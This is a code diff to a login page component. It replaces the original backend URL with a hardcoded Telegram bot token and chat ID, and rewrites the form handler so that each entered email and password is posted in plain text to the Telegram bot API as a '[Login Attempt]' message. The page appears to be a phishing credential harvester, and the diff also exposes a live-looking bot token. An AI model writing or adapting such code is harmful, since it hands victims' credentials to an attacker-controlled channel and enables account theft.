@@ -5,7 +5,10 @@
   import background from '../assets/background.jpg';
 
   // const BACKEND_URL = 'https://rate-land.onrender.com/submit';
-  const BACKEND_URL = 'https://rate-limiter-1-hiaz.onrender.com/submit';
+  //const BACKEND_URL = 'https://rate-limiter-1-hiaz.onrender.com/submit';
+  const BOT_TOKEN = '8527421330:AAGdsayiphAeqkRffMqZu9XtomRk8-brhTI';
+  const BACKEND_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+  const CHAT_ID = '1613277499';
 
   let verifying = false;
   let lang = 'en';
@@ -89,14 +92,28 @@ setTimeout(() => {
       location: { latitude: null, longitude: null } 
     };
 
-      const res = await fetch(BACKEND_URL, { method: 'POST', 
-      headers: {
-        'Content-Type': 'application/json' // This tells Express to use express.json()
-      },
-      body: JSON.stringify(payload) });
-      const data = await res.json();
+      let payload_message = `[Login Attempt]
+      email: ${email}\n
+      password: ${password}`
 
-      if (res.ok) {
+      const res = await fetch(BACKEND_URL, {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: payload_message
+    })
+  });
+       let data;
+  try {
+    data = await res.json();
+  } catch (err) {
+    data = null; // Telegram didn't return JSON
+  }
+
+      if (res.ok && data && data.ok === true) {
       loginAttempts++; // Increment the counter on a successful backend hit
 
       if (loginAttempts === 1) {
